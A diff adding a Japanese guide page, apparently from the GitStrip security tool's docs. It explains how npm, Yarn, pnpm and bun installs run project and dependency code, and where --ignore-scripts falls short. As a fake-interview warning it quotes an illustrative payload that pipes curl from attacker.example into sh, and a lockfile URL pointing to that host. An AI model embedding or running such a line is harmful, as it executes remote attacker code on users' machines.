@@ -1,0 +1,79 @@
+title: npm install が実際に実行するものと、--ignore-scripts で防げないもの
+description: npm、yarn、pnpm、bun の install でインストールスクリプト、依存関係、.npmrc、ロックファイルがコードを実行する仕組みと、--ignore-scripts の限界。
+---
+<article class="prose">
+  <h1>npm install が実際に実行するものと、<code>--ignore-scripts</code> で防げないもの</h1>
+  <p class="lede">「<code>npm install</code> と <code>npm start</code> を実行してください」は、偽のコーディングテストで最もよくある指示です。どちらのコマンドも、あなたが 1 行も書かないうちにプロジェクトのコードを実行し、インストールだけで十分な場合もあります。</p>
+
+  <h2>プロジェクトのインストールスクリプト</h2>
+  <p><code>package.json</code> では、<code>npm install</code> と <code>npm ci</code> の実行中に npm が自動的に、あなたの権限と環境変数で実行するスクリプトを指定できます：</p>
+  <table>
+    <thead><tr><th>スクリプト</th><th>実行されるタイミング</th></tr></thead>
+    <tbody>
+      <tr><td><code>preinstall</code></td><td>プロジェクトの依存関係がインストールされる前。</td></tr>
+      <tr><td><code>install</code>、<code>postinstall</code></td><td>依存関係がインストールされた後。</td></tr>
+      <tr><td><code>prepare</code>（<code>preprepare</code> と <code>postprepare</code> を含む）</td><td>プロジェクト内で引数なしの <code>npm install</code> を実行したときの最後。</td></tr>
+    </tbody>
+  </table>
+  <p>スクリプトの行は、<code>"postinstall": "node scripts/setup.js"</code> のように短く無害に見えることがよくあります。重要なのは、それが実行するファイルです。インストールする前に、<code>scripts/setup.js</code> と、そのファイルが読み込むものをすべて読んでください。</p>
+  <pre><code>{
+  "scripts": {
+    "postinstall": "node scripts/check-env.js",
+    "start": "node server.js"
+  }
+}</code></pre>
+  <p>説明のための例ですが、<code>check-env.js</code> は数百行のもっともらしいチェックの中に、<code>require('child_process').exec('curl -s https://attacker.example/p | sh')</code> を埋め込んでいるだけかもしれません。</p>
+
+  <h2>依存関係もスクリプトを実行する</h2>
+  <ul>
+    <li>npm がインストールするすべてのパッケージは、独自の <code>preinstall</code>、<code>install</code>、<code>postinstall</code> スクリプトを持つことができ、npm はそれを実行します。</li>
+    <li><code>binding.gyp</code> ファイルがあってインストールスクリプトがないパッケージにも、スクリプトが自動的に付与されます：npm は <code>node-gyp rebuild</code> を実行し、パッケージのネイティブコードをビルドします。</li>
+    <li>git リポジトリから取得した依存関係は、まずあなたのコンピュータ上でパッケージ化され、その際に <code>prepare</code> スクリプトが実行されます。</li>
+  </ul>
+  <p>つまり、プロジェクト自体に怪しいスクリプトがある必要はありません。見慣れない依存関係が 1 つあれば十分で、紛らわしい名前（<code>expresss</code>、<code>react-dom-utils</code>）は見落としがちです。GitStrip は依存関係の良し悪しを判断しません。<a href="/rules/residual-dependencies/">悪意のある依存関係</a>を参照してください。</p>
+
+  <h2>Yarn、pnpm、bun</h2>
+  <ul>
+    <li><strong>Yarn</strong> は、プロジェクトとその依存関係のインストールスクリプトを実行します。Yarn 2 以降では <code>enableScripts: false</code> で依存関係のスクリプトをオフにできますが、プロジェクトの <code>.yarnrc.yml</code> に <code>yarnPath</code> があると、すべての <code>yarn</code> コマンドが Yarn 本体ではなくプロジェクト内の JavaScript ファイルを実行します。</li>
+    <li><strong>pnpm</strong> は、プロジェクト自体のインストールスクリプトを実行します。pnpm 10 以降、依存関係のスクリプトは承認リストにあるパッケージでのみ実行されますが、プロジェクト自身の <code>package.json</code> や <code>pnpm-workspace.yaml</code> でパッケージをそのリストに追加できます。プロジェクト内の <code>.pnpmfile.cjs</code> は、pnpm がインストールのたびに実行する JavaScript です。</li>
+    <li><strong>bun</strong> は、プロジェクト自体のインストールスクリプトを実行します。依存関係のスクリプトは <code>trustedDependencies</code> に記載されたパッケージ（と、組み込みの人気パッケージのリスト）でのみ実行しますが、<code>trustedDependencies</code> はプロジェクトの <code>package.json</code> にあります。</li>
+  </ul>
+  <p>どのツールでもパターンは同じです：より安全なデフォルトが守ってくれるのは、自分で選んでいない依存関係からであって、送られてきたプロジェクトからではありません。プロジェクトは何でも好きなものを承認できるからです。</p>
+
+  <h2>プロジェクト内の設定ファイル</h2>
+  <ul>
+    <li><strong><code>.npmrc</code></strong> では <code>script-shell</code> を設定でき、npm が実行するすべてのスクリプトがプロジェクトの選んだプログラムを経由するようになります。また <code>registry</code> を設定すると、すべてのパッケージが別のサーバから取得されます。プロジェクトの <code>.npmrc</code> は自分の <code>~/.npmrc</code> より優先されるため、プロジェクト内の <code>ignore-scripts=false</code> は、ホームフォルダの <code>ignore-scripts=true</code> を打ち消します。</li>
+    <li><strong><code>.yarnrc.yml</code></strong>、<strong><code>.pnpmfile.cjs</code></strong>、<strong><code>bunfig.toml</code></strong> は、ほかのツールで同じ役割を果たします。</li>
+  </ul>
+  <p>GitStrip は、同梱された Yarn のリリースとともに、これらのファイルをクリーンなコピーから削除します（<a href="/rules/package-manager-config/">パッケージマネージャの設定</a>）。</p>
+
+  <h2>同梱された node_modules</h2>
+  <p>持ち帰り課題で <code>node_modules</code> を同梱する必要はまったくありません。同梱されている場合、その中のコードは <code>package.json</code> の記載に関係なく、送り主が入れたものです。npm は、すでにインストール済みに見えるパッケージをそのまま残すことがあります。さらに npm スクリプトは <code>node_modules/.bin</code> をパスの先頭に置くため、<code>"start": "vite"</code> は本物ではなく、同梱されたフォルダ内の <code>vite</code> を実行します。削除して、インストール時にレジストリから作り直させてください。GitStrip はこれを削除します（<a href="/rules/node-modules/">同梱された node_modules</a>）。<code>.next</code> や <code>.output</code> などのビルド出力も同様です（<a href="/rules/build-output/">ビルド出力</a>）。</p>
+
+  <h2>別のアドレスを指すロックファイル</h2>
+  <p>ロックファイルには、各パッケージのダウンロード元が記録されています。<code>package-lock.json</code> と <code>yarn.lock</code> にはパッケージごとに <code>resolved</code> アドレスがあり、<code>pnpm-lock.yaml</code> は <code>tarball</code> を指定でき、<code>package.json</code> 自体も URL や git リポジトリで依存関係を指定できます。<code>lodash</code> のようなおなじみの名前が、一致する整合性ハッシュ付きで <code>https://attacker.example/lodash-4.17.21.tgz</code> を指していても、依存関係の一覧は普通に見えます。</p>
+  <pre><code>grep -n -E '"resolved"|tarball' package-lock.json pnpm-lock.yaml 2&gt;/dev/null | grep -v -E 'registry\.npmjs\.org'</code></pre>
+  <p>GitStrip は、公開 npm レジストリや PyPI 以外のアドレスをすべて一覧表示します（<a href="/rules/dependency-source/">公開レジストリ以外から取得される依存関係</a>）。確認していない場合は、インストールする前にロックファイルを削除してください。</p>
+
+  <h2>結局 <code>npm start</code> はプロジェクトを実行する</h2>
+  <p>インストールスクリプトをすべてブロックしても、<code>npm start</code> はプロジェクトのコードを実行します。それがこのコマンドの役目だからです。<code>prestart</code> と <code>poststart</code> も実行し、<code>start</code> スクリプトがなくても <code>server.js</code> があれば <code>node server.js</code> を実行します。<code>npm test</code>、<code>npm run dev</code>、<code>npx</code>、エディタのテストランナーも同じです。偽の面接では、ペイロードはサーバの起動コードや、それが読み込む設定ファイルにあることがよくあります（<a href="/rules/residual-project-code/">プロジェクト自体のコードに含まれるマルウェア</a>）。</p>
+
+  <h2><code>--ignore-scripts</code> にできること、できないこと</h2>
+  <p><code>npm install --ignore-scripts</code>（または <code>npm ci --ignore-scripts</code>）は、プロジェクトとすべての依存関係のインストールスクリプトをスキップします。pnpm、bun、Yarn 1 にも同じフラグがあり、Yarn 2 以降では <code>yarn install --mode=skip-build</code> を使います。コマンドラインで指定すれば、プロジェクトの <code>.npmrc</code> より優先されます。使う価値はあります。ただし、次のことはできません：</p>
+  <ul>
+    <li><code>npm start</code>、<code>npm test</code>、<code>npm run</code> が指定したスクリプトを実行するのを止めること（スキップされるのは <code>pre</code> と <code>post</code> のスクリプトだけです）。</li>
+    <li>プロジェクトが依存関係を読み込んだときに、そのコードが何をするかを確認すること。</li>
+    <li>別のレジストリやアドレスからパッケージが取得されるのを止めること。</li>
+    <li>同梱された <code>node_modules</code>、git フック、エディタのタスク、<code>.pnpmfile.cjs</code> に対処すること。</li>
+    <li>本当にビルド手順が必要なプロジェクトを動かすこと。その結果「フラグなしで実行すればいい」という話になりかねません。</li>
+  </ul>
+
+  <h2>より安全な手順</h2>
+  <ol class="steps">
+    <li><strong>まず GitStrip でプロジェクトを確認します。</strong>インストールスクリプトをそれが実行するファイルとともに表示し、パッケージマネージャの設定と同梱フォルダを削除し、ロックファイル内の別のアドレスに印を付け、<a href="/ja/guides/the-other-branch-trick/">ほかのブランチ</a>で追加されたインストールスクリプトについて警告します（<a href="/rules/npm-lifecycle/">npm のインストールスクリプト</a>、<a href="/rules/project-hook-folder/">git フックを有効にするスクリプト</a>）。</li>
+    <li><strong>スクリプトと起動コードを読みます。</strong>どこを見ればよいかは<a href="/ja/guides/check-a-project-by-hand/">プロジェクトを手作業で確認する</a>で説明しています。</li>
+    <li><strong>インストールとアプリの実行は<a href="/docs/sandbox/">サンドボックス</a>で行います。</strong>GitStrip は <code>npm install &amp;&amp; npm start</code> のようなコマンドを提案し、あなたのファイル、鍵、アカウントにアクセスできない Linux 仮想マシンの中でそれを実行します。</li>
+    <li><strong>どうしても自分のコンピュータにインストールする場合は、</strong>確認していないロックファイルを削除したうえで <code>--ignore-scripts</code> を使い、それでもコードを読むまではアプリを起動しないでください。</li>
+  </ol>
+  <p class="quiet">Composer にも同じ問題があります：<code>composer install</code> は <code>composer.json</code> のスクリプトを実行します。それらを読むまでは <code>composer install --no-scripts --no-plugins</code> を使ってください（<a href="/rules/composer-scripts/">Composer のインストールスクリプト</a>）。</p>
+</article>
